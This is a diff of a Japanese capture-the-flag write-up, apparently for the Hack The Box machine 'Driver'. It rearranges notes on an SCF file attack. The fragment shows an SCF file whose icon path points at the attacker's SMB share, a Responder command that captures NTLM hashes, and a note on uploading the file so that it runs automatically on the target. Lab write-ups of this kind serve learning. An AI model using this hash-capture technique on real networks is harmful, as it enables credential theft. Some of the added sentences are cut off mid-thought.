@@ -110,6 +110,13 @@ Nmap done: 1 IP address (1 host up) scanned in 31.72 seconds
 
 "SMB exploit upload"で検索すると、[SMB Share – SCF File Attacks](https://pentestlab.blog/2017/12/13/smb-share-scf-file-attacks/)というページがみつかった。
 
+[responder](https://github.com/SpiderLabs/Responder)はSMB Auth Serverとして動作させることができる？
+```text
+$ responder --lm -v -I tun0
+
+```
+
+
 
 ```text
 ┌──(kali㉿kali)-[~/htb/driver]
@@ -122,13 +129,8 @@ IconFile=\\10.10.14.2\share\pentestlab.ico
 Command=ToggleDesktop
 
 ```
-[responder](https://github.com/SpiderLabs/Responder)は、
-
-```text
-$ responder --lm -v -I tun0
-
-```
-
+Serverを動かしておいて、上記ファイルをサイトからhash.scfをDriverとしてアップロードする。
+hash.scfをアップロードすることで、Server側で自動実行され、
 
 ### SMBに繋いでみる。
 ```text
